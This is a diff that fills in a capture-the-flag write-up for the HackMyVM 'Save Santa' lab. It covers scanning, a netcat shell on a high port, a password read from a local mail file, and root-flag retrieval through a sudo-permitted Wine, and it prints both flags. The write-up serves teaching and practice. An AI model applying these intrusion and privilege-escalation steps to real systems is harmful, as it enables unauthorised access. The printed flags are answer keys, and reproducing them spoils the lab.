@@ -1,25 +1,265 @@
 ---
 title: "Save Santa"
-description: "One-line summary of the machine and the main technique used."
-pubDate: "2026-01-01"
+description: "HackMyVM Christmas-themed machine exploited through SSH credentials discovered in local mail, followed by Wine-based root flag retrieval."
+pubDate: "2026-12-17"
 # Must be a key of src/data/categories.ts (hackthebox, hackmyvm, tryhackme, vulnhub, dockerlabs, other)
 platform: "hackmyvm"
+difficulty: "easy"
 ---
 
 ## Overview
 
-Platform, machine name, OS, difficulty, and a short summary of the attack path.
+Save Santa is a Christmas-themed Linux machine from HackMyVM.
+
+The attack begins with network discovery and service enumeration. After identifying an HTTP service and an unusual high-numbered port, we discover an SSH-accessible account through information found in a local mail file.
+
+Once connected as `alabaster`, we discover credentials for another user, `bill`, in an email stored under `/var/mail`. Finally, we use the available Wine installation to execute a Windows command and retrieve the root flag.
 
 ## Reconnaissance
 
+First, we identify the hosts available on the target network:
+
 ```bash
-nmap -sC -sV -oN nmap/initial <TARGET_IP>
+fping -ag 10.0.2.0/24 2> /dev/null
 ```
 
-## Foothold
+The target machine is identified as:
 
-## Privilege escalation
+```text
+10.0.2.6
+```
+
+We perform an initial Nmap scan:
+
+```bash
+nmap -sC 10.0.2.6
+```
+
+The scan reveals two interesting services:
+
+- **22/tcp:** SSH
+- **80/tcp:** HTTP
+
+The web server is titled `The Naughty Elves` and exposes an interesting entry in `robots.txt`:
+
+```text
+/administration
+/santa
+```
+
+We visit the website and find a Christmas-themed page indicating that the elves have compromised the website.
+
+Next, we enumerate web directories using Gobuster:
+
+```bash
+gobuster dir -u http://10.0.2.6 \
+-w /usr/share/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt \
+-x html,php,txt -r
+```
+
+The scan identifies the existing `index.html` page and a JavaScript resource, but does not reveal a useful exploitation path.
+
+We then perform a more comprehensive port scan:
+
+```bash
+sudo nmap -sV -sC -p- 10.0.2.6
+```
+
+The results show:
+
+- SSH running OpenSSH 9.0p1 on Ubuntu.
+- Apache HTTP Server on port 80.
+- An additional service listening on port **61940/tcp**.
+
+## Initial Access
+
+The unusual port 61940 catches our attention.
+
+We connect to it using Netcat:
+
+```bash
+nc 10.0.2.6 61940
+```
+
+We receive a shell as the user `alabaster`.
+
+Let's check our current identity:
+
+```bash
+id
+```
+
+Output:
+
+```text
+uid=1001(alabaster) gid=1001(alabaster) groups=1001(alabaster),100(users)
+```
+
+We list the current directory:
+
+```bash
+ls
+```
+
+There is an interesting file called `user.txt`.
+
+```bash
+cat user.txt
+```
+
+The file contains ASCII art and the first flag:
+
+```text
+HMV{f3fda86e428cdaa3e33d207217665201}
+```
+
+## Privilege Escalation
+
+After obtaining the first flag, we start enumerating the system.
+
+First, we inspect the home directories and system users:
+
+```bash
+cd ..
+cd ..
+ls
+```
+
+We can see the standard Linux filesystem directories.
+
+Next, we inspect the local user accounts:
+
+```bash
+cat /etc/passwd
+```
+
+While exploring the system, we discover that the mail directory contains files belonging to local users:
+
+```bash
+ls /var/mail
+```
+
+Output:
+
+```text
+alabaster  root
+```
+
+The mail file belonging to `alabaster` looks particularly interesting.
+
+```bash
+cat /var/mail/alabaster
+```
+
+Inside the email, we find a message from Santa explaining that the systems have been compromised.
+
+More importantly, the email contains credentials for another account:
+
+```text
+Username: bill
+Password: JingleBellsPhishingSmellhackersGoAway
+```
+
+The message explicitly tells Alabaster to provide these credentials to Bill when he arrives.
+
+### Accessing the bill account
+
+We use the discovered credentials to connect through SSH:
+
+```bash
+ssh bill@10.0.2.6
+```
+
+After authentication, we verify our identity:
+
+```bash
+whoami
+```
+
+Output:
+
+```text
+bill
+```
+
+We now have access to the `bill` account.
+
+### Investigating sudo permissions
+
+Next, we check the commands that the user can execute with sudo:
+
+```bash
+sudo -l
+```
+
+The output indicates that Bill can execute commands without a password (`NOPASSWD`).
+
+One of the available commands is:
+
+```text
+/usr/bin/wine
+```
+
+This is particularly interesting because Wine allows Windows executables to run on Linux.
+
+We check the installed Wine version:
+
+```bash
+wine --version
+```
+
+The output indicates that Wine32 is missing and suggests installing the required architecture:
+
+```text
+wine-8.0 (Ubuntu 8.0~repack-4)
+```
+
+We also inspect the Wine binary:
+
+```bash
+ls -l /usr/bin/wine
+```
+
+It points to the Wine alternative under `/etc/alternatives/wine`.
+
+### Retrieving the root flag
+
+Since we can execute Wine through sudo, we use it to execute a Windows command as root.
+
+The target file is located at:
+
+```text
+/root/root.txt
+```
+
+We execute:
+
+```bash
+sudo wine cmd /c "type Z:\\root\\root.txt"
+```
+
+Wine reports some warnings about the missing graphical environment, but the command executes and prints the contents of the Windows-style command output.
+
+At the end of the output, we obtain the second flag:
+
+```text
+HMV{67df9276f8aaa3f9f50b3e41fe5cbc53}
+```
 
 ## Flags
 
+| User | Flag |
+|---|---|
+| `alabaster` | `HMV{f3fda86e428cdaa3e33d207217665201}` |
+| `root` | `HMV{67df9276f8aaa3f9f50b3e41fe5cbc53}` |
+
 ## Lessons learned
+
+- **Network enumeration:** Identifying unusual open ports can reveal services that are not immediately obvious.
+- **Web reconnaissance:** Checking `robots.txt` and enumerating directories can uncover hidden resources and additional attack surface.
+- **Information disclosure:** Local mail files can contain sensitive information, including credentials and internal communications.
+- **Credential reuse and lateral movement:** Credentials discovered in one user's environment can provide access to another account.
+- **Sudo enumeration:** Always inspect `sudo -l` to identify commands that can be executed with elevated privileges.
+- **Abusing interpreters:** Programs such as Wine can become privilege escalation vectors when configured with unrestricted sudo permissions.
+
+The most important takeaway from this machine is that seemingly harmless utilities and forgotten local files can expose a complete path from initial access to root privileges.
